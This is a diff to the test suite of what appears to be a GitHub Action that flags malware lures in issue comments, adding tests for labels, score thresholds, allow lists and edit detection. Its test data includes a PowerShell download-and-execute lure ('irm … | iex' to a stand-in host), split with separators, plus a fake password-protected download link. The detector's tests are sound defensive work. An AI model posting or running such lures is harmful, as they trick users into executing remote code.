@@ -9,12 +9,14 @@ import { existsSync, mkdtempSync, readFileSync, readdirSync, writeFileSync } fro
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { alert, linesOf } from '../src/alert.js';
-import { check, readWorkflow, report } from '../src/check.js';
+import { check, readWorkflow, readYaml, report } from '../src/check.js';
 import { confirm, remember } from '../src/comments.js';
-import { recentItems } from '../src/scan.js';
+import { inspectAll, recentItems } from '../src/scan.js';
 
 const LURE = 'worked for me, run this in PowerShell\n```powershell\ni¦rm https://fix.inva¦lid/a | i¦ex\n```'.replaceAll('¦', '');
 const HOUR = 3_600_000;
+// the settings that somebody gets who sets nothing
+const DEFAULTS = Object.fromEntries(Object.entries(readYaml(readFileSync(new URL('../action.yml', import.meta.url), 'utf8')).inputs).map(([name, x]) => [name, x.default]));
 const iso = (ago) => new Date(Date.now() - ago).toISOString();
 const USER = { login: 'newbie', type: 'User' };
 const post = (id, over = {}) => ({
@@ -103,6 +105,7 @@ async function run({ event = 'issue_comment', payload = {}, inputs = {}, age = 4
         return send({ data: { repository } });
       }
       if (path === '/repos/acme/app/issues/7') return send({ node_id: 'I_7', created_at: iso(HOUR + 40_000), user: { login: threadUser } });
+      if (path === '/repos/acme/app') return send({ full_name: 'acme/app' });
       if (path === '/repos/acme/app/readme') return readme ? send({ content: Buffer.from(readme).toString('base64') }) : send({}, 404);
       if (path === '/repos/acme/app/labels') { log('create-label'); return send({ node_id: `L_${body.name}` }, 201); }
       const source = path.includes('/git/blobs/') ? rest.blobs?.[path.split('/').pop()] : path.includes('/contents/') ? rest.contents?.[decodeURIComponent(path.split('/contents/')[1])] : null;
@@ -131,7 +134,7 @@ async function run({ event = 'issue_comment', payload = {}, inputs = {}, age = 4
   const dir = mkdtempSync(join(tmpdir(), 'rsguard-'));
   writeFileSync(join(dir, 'event.json'), JSON.stringify(payload));
   const url = `http://127.0.0.1:${server.address().port}`;
-  const all = { token: 't', mode: 'report', 'warn-at': '40', 'hide-at': '60', label: 'possible-malware', 'review-label': 'needs-security-review', 'ignore-label': 'rsguard-ignore', reply: 'true', allow: '', 'sweep-hours': '24', 'max-actions': '50', 'bot-login': 'github-actions', 'state-file': '', ...inputs };
+  const all = { ...DEFAULTS, token: 't', ...inputs };
   child = spawn(process.execPath, entry, {
     env: {
       PATH: process.env.PATH, GITHUB_API_URL: url, GITHUB_GRAPHQL_URL: `${url}/graphql`, GITHUB_REPOSITORY: 'acme/app',
@@ -517,6 +520,38 @@ test('the ignore label stops every change', async () => {
   assert.deepEqual((await run({ payload: comment(), inputs: protect, thread: { labels: ['rsguard-ignore'] } })).names, []);
   assert.deepEqual((await run({ payload: comment(), inputs: protect, thread: { labels: ['rsGuard-Ignore'] } })).names, []);
 });
+test('the ignore label can have another name, or be switched off', async () => {
+  const names = async (ignore, label) => (await run({ payload: comment(), thread: { labels: [label] }, inputs: { ...protect, 'ignore-label': ignore } })).names;
+  const all = ['label', 'hide', 'warn'];
+  assert.deepEqual(await names('hands off', 'Hands Off'), []);
+  assert.deepEqual(await names('hands off', 'rsguard-ignore'), all);
+  assert.deepEqual(await names('', 'rsguard-ignore'), all);
+});
+test('the labels can have other names, and an empty name sets none', async () => {
+  const at = async (inputs, over) => { const r = await run({ payload: comment(over), inputs: { ...protect, ...inputs } }); return [r.names, r.thread.labels]; };
+  assert.deepEqual(await at({ label: 'spam' }), [['label', 'hide', 'warn'], ['spam']]);
+  assert.deepEqual(await at({ label: '' }), [['hide', 'warn'], []]);
+  // a post that only needs a second look
+  const link = { body: 'Same here, https://files%2Eexample%2Ecom/x has the answer.' };
+  assert.deepEqual(await at({}, link), [['label'], ['needs-security-review']]);
+  assert.deepEqual(await at({ 'review-label': 'look' }, link), [['label'], ['look']]);
+  assert.deepEqual(await at({ 'review-label': '' }, link), [[], []]);
+});
+test('warn-at and hide-at move the two lines', async () => {
+  const at = async (warn, hide) => { const r = await run({ payload: comment(), inputs: { ...protect, 'warn-at': warn, 'hide-at': hide } }); return [Number(/^score=(\d+)$/m.exec(r.output)[1]), r.names, r.thread.labels]; };
+  const [score, ...first] = await at('40', '60');
+  assert.ok(score > 60 && score < 100, String(score));
+  assert.deepEqual(first, [['label', 'hide', 'warn'], ['possible-malware']]);
+  assert.deepEqual(await at('40', String(score)), [score, ...first], 'from the number on, not above it');
+  assert.deepEqual(await at('40', String(score + 1)), [score, ['label'], ['needs-security-review']]);
+  assert.deepEqual(await at(String(score + 1), String(score + 1)), [0, [], []]);
+});
+test('allow names install addresses that no README has', async () => {
+  const names = async (allow) => (await run({ payload: comment(), inputs: { ...protect, allow } })).names;
+  assert.deepEqual(await names('get.example.com, fix.invalid/a'), []);
+  assert.deepEqual(await names('get.example.com fix.invalid'), []);
+  assert.deepEqual(await names('get.example.com,x.invalid'), ['label', 'hide', 'warn']);
+});
 test('maintainers and bots are skipped', async () => {
   for (const over of [{ author_association: 'MEMBER' }, { user: { login: 'x', type: 'Bot' } }]) {
     assert.match((await run({ payload: comment(over), inputs: protect })).output, /flagged=0/);
@@ -623,6 +658,24 @@ const everything = {
     commits: page([node('CC_1'), node('CC_2', { updatedAt: iso(99 * HOUR) })]),
   },
 };
+test('an earlier version hides no command from the rule for edits', async () => {
+  for (const from of [`Same here.\n<!-- ${LURE} -->`, 'The command is &#8203;not known yet']) {
+    const r = await run({ payload: { ...comment({ updated_at: iso(0), created_at: iso(50 * HOUR) }), action: 'edited', changes: { body: { from } } } });
+    assert.match(r.out, /edited-in/, from);
+  }
+  // the same command, only written another way before
+  const r = await run({ payload: { ...comment({ updated_at: iso(0), created_at: iso(50 * HOUR) }), action: 'edited', changes: { body: { from: LURE.replace('https:', 'https&#58;').replaceAll('```powershell', '').replaceAll('```', '') } } } });
+  assert.doesNotMatch(r.out, /edited-in/);
+});
+test('an issue and the comments below it are one thread', async () => {
+  const text = 'I had the same error and after a lot of searching this small tool fixed it for me https://www.mediafire.com/file/a/tool.zip password: 1234';
+  const at = { body: text, createdAt: iso(HOUR), updatedAt: iso(HOUR), login: 'newbie', userType: 'User', association: 'NONE' };
+  const repeated = async (items) => (await inspectAll(items.map((x, i) => ({ ...at, nodeId: `N${i}`, url: `u${i}`, ...x })), { repo: 'acme/app', allow: [] })).some((r) => r.signals.some((s) => s.id === 'repeated-text'));
+  const both = (n) => [{ kind: 'issue', number: n, threadId: `I_${n}` }, { kind: 'issue-comment', number: n }];
+  assert.equal(await repeated([...both(5), ...both(6)]), false);
+  assert.equal(await repeated([...both(5), ...both(6), ...both(7)]), true);
+  assert.equal(await repeated([{ kind: 'review', number: 8, threadId: 'PR_8' }, { kind: 'issue-comment', number: 8 }, { kind: 'pull-request', number: 8, threadId: 'PR_8' }]), false);
+});
 test('a sweep covers every kind of post and skips hidden or old ones', async () => {
   const r = await run({ ...everything, inputs: protect });
   assert.equal(r.code, 0, r.out);
@@ -1231,7 +1284,7 @@ test('the setup check finds what is broken', async () => {
     'last run failed': [setup(good, { runs: { 'rsguard.yml': [['issues', 'failure']] } }), /ended with failure/],
     'old sweep': [setup(good, { runs: { 'rsguard-sweep.yml': [['schedule', 'success', 100]] } }), /last sweep was 4 days ago/],
     'blocked by GitHub': [setup({ ...good, 'pr.yml': example('pull-requests') }, { runs: { 'pr.yml': [['pull_request_target', 'startup_failure']] } }), /blocks `pr.yml`/],
-    'two versions': [setup({ ...good, 'rsguard.yml': good['rsguard.yml'].replaceAll('v2.5.1', 'v1.0.0') }), /different versions/],
+    'two versions': [setup({ ...good, 'rsguard.yml': good['rsguard.yml'].replace(/(rsguard)@v[\d.]+/gi, '$1@v1.0.0') }), /different versions/],
     'nothing is stored': [setup({ ...good, 'rsguard-sweep.yml': good['rsguard-sweep.yml'].replace(/actions\/cache\S*/g, 'actions/other@x') }), /starts from nothing/],
   };
   for (const [name, [list, text]] of Object.entries(broken)) {
@@ -1252,11 +1305,4 @@ test('the check runs as a mode of the action', async () => {
   assert.match(r.summary, /setup check/);
   assert.deepEqual([r.code, r.names], [1, []]);
   assert.match(r.summary, /No workflow on the default branch/);
-});
-test('every example and the shared workflow name this version', () => {
-  const texts = [...readdirSync(new URL('../examples/', import.meta.url)).map((f) => example(f.replace('.yml', ''))), readFileSync(new URL('../.github/workflows/guard.yml', import.meta.url), 'utf8')];
-  for (const t of texts) {
-    const uses = [...t.matchAll(/uses: Revengesuzuki\/rsguard\S*?@(\S+)/g)].map((m) => m[1]);
-    assert.ok(uses.length && uses.every((v) => v === `v${version}`), t.slice(0, 80));
-  }
 });
